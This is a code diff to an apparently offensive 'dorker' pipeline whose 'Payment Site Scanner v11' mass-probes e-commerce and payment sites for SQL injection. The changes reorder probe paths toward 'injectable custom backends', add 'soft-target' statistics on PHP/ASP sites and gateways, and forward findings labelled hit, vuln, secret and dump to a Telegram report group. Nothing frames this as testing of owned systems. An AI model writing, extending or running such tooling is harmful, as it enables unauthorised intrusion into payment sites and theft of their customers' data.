@@ -2041,6 +2041,7 @@ class MadyDorkerPipeline:
 
         Rate-limited to 1 message per 2 seconds to avoid Telegram flood-control
         errors that occur when rapid back-to-back cycle-start messages fire.
+        Retries once on timeout before dropping.
         """
         # Enforce ≥2s between sends (Telegram flood control)
         _now = asyncio.get_event_loop().time()
@@ -2050,19 +2051,26 @@ class MadyDorkerPipeline:
         self._last_tg_send = asyncio.get_event_loop().time()
 
         if self._bot and self._chat_id:
-            try:
-                await asyncio.wait_for(
-                    self._bot.send_message(
-                        chat_id=self._chat_id,
-                        text=text,
-                        parse_mode="HTML",
-                    ),
-                    timeout=15.0,  # v10h.2: hard cap — was hanging indefinitely
-                )
-            except asyncio.TimeoutError:
-                logger.warning("Progress send timed out (>15s) — dropped")
-            except Exception as e:
-                logger.error(f"Progress send failed: {e}")
+            for _attempt in range(2):  # retry once on timeout
+                try:
+                    await asyncio.wait_for(
+                        self._bot.send_message(
+                            chat_id=self._chat_id,
+                            text=text,
+                            parse_mode="HTML",
+                        ),
+                        timeout=30.0,  # v11: bumped 15→30s, retry once
+                    )
+                    return  # success
+                except asyncio.TimeoutError:
+                    if _attempt == 0:
+                        logger.warning("Progress send timed out (>30s) — retrying…")
+                        await asyncio.sleep(3)
+                    else:
+                        logger.warning("Progress send timed out on retry — dropped")
+                except Exception as e:
+                    logger.error(f"Progress send failed: {e}")
+                    return  # non-timeout errors: don't retry
         # Also forward findings (HIT / vuln / secret / dump) to report group
         if self._report_chat_id and self._report_chat_id != self._chat_id:
             keywords = (
@@ -6918,19 +6926,23 @@ class MadyDorkerPipeline:
         _max_concurrent = getattr(self.config, 'pay_scan_concurrent', 30)
 
         # Common e-commerce paths with test parameters for probe URL construction
+        # Ordered by likelihood of hitting injectable custom backends
         _PROBE_PATHS = [
-            "/checkout?id=1",
-            "/cart?item=1",
-            "/payment?order_id=1",
-            "/product?id=1",
-            "/order?id=1",
-            "/shop?product_id=1",
-            "/buy?item=1",
-            "/?id=1",
             "/index.php?id=1",
             "/products.php?id=1",
-            "/catalog?category_id=1",
-            "/store?pid=1",
+            "/product.php?id=1",
+            "/shop.php?id=1",
+            "/cart.php?id=1",
+            "/checkout.php?id=1",
+            "/catalog.php?id=1",
+            "/order.php?id=1",
+            "/category.php?id=1",
+            "/item.php?id=1",
+            "/detail.php?id=1",
+            "/view.php?id=1",
+            "/product?id=1",
+            "/checkout?id=1",
+            "/?id=1",
         ]
 
         await asyncio.sleep(_initial_delay)
@@ -6949,14 +6961,32 @@ class MadyDorkerPipeline:
                     continue
 
                 _total_db = self.db.payment_site_count()
-                logger.info(f"[PayScan] 🎯 Scanning batch of {len(unscanned)} / {_total_db} total payment sites")
+
+                # Compute batch stats for soft-target visibility
+                _php_asp_count = sum(1 for s in unscanned if '.php' in s['url'].lower() or '.asp' in s['url'].lower())
+                _param_count = sum(1 for s in unscanned if s.get('has_params'))
+                _avg_score = sum(s.get('target_score', 0) for s in unscanned) / max(len(unscanned), 1)
+                _top_gw = {}
+                for s in unscanned:
+                    gw = s.get('gateway', 'Unknown')
+                    _top_gw[gw] = _top_gw.get(gw, 0) + 1
+                _top3_gw = ', '.join(f"{k}({v})" for k, v in sorted(_top_gw.items(), key=lambda x: -x[1])[:3])
+
+                logger.info(
+                    f"[PayScan] 🎯 Scanning batch of {len(unscanned)} / {_total_db} total | "
+                    f"PHP/ASP={_php_asp_count} params={_param_count} avg_score={_avg_score:.0f} | {_top3_gw}"
+                )
 
                 await self._send_progress(
                     f"━━━━━━━━━━━━━━━━━━━━\n"
                     f"🎯💰 <b>Payment Site Scanner v11</b>\n\n"
                     f"<b>Batch:</b> {len(unscanned)} sites\n"
                     f"<b>Total in DB:</b> {_total_db:,}\n"
-                    f"<b>Probing:</b> stored URLs + checkout paths\n"
+                    f"<b>PHP/ASP targets:</b> {_php_asp_count}\n"
+                    f"<b>With params:</b> {_param_count}\n"
+                    f"<b>Avg target score:</b> {_avg_score:.0f}\n"
+                    f"<b>Top gateways:</b> {_top3_gw}\n"
+                    f"<b>Probing:</b> up to 4 URLs/site\n"
                     f"━━━━━━━━━━━━━━━━━━━━"
                 )
 
@@ -6979,9 +7009,10 @@ class MadyDorkerPipeline:
                         domain = site['domain']
                         stored_url = site['url']
 
-                        # ── Construct probe URLs (max 2 per site) ──
-                        # Stored URL is known-reachable; just ensure it has
-                        # query params so the SQLi scanner will test it.
+                        # ── Construct probe URLs (max 4 per site) ──
+                        # Soft-target strategy: if the URL already has PHP/ASP
+                        # params, use it directly. Otherwise try multiple
+                        # injectable paths on the same origin.
                         probe_urls = []
 
                         # 1. Stored URL — always first (known reachable)
@@ -6991,16 +7022,23 @@ class MadyDorkerPipeline:
                             # Append test param to make it injectable
                             probe_urls.append(stored_url + ("&" if "?" in stored_url else "?") + "id=1")
 
-                        # 2. One checkout probe on same origin (only if stored URL has no params)
-                        if not (site.get('has_params')):
-                            try:
-                                _pu = urlparse(stored_url)
-                                _origin = f"{_pu.scheme}://{_pu.netloc}"
-                                _checkout = _origin + "/?id=1"
-                                if _checkout not in probe_urls:
-                                    probe_urls.append(_checkout)
-                            except Exception:
-                                pass
+                        # 2. Extra probe paths on same origin (up to 3 more)
+                        try:
+                            _pu = urlparse(stored_url)
+                            _origin = f"{_pu.scheme}://{_pu.netloc}"
+                            # Pick probes based on URL pattern
+                            _is_php_asp = '.php' in stored_url.lower() or '.asp' in stored_url.lower()
+                            if _is_php_asp:
+                                # Already a dynamic site — try a couple more PHP probes
+                                _extra = [_origin + p for p in _PROBE_PATHS[:3]]
+                            else:
+                                # Generic site — try top injectable paths
+                                _extra = [_origin + p for p in _PROBE_PATHS[:4]]
+                            for ep in _extra:
+                                if ep not in probe_urls and len(probe_urls) < 4:
+                                    probe_urls.append(ep)
+                        except Exception:
+                            pass
 
                         # Create tasks — skip_precheck=True since these are
                         # known-reachable domains (discovered by payment discovery)
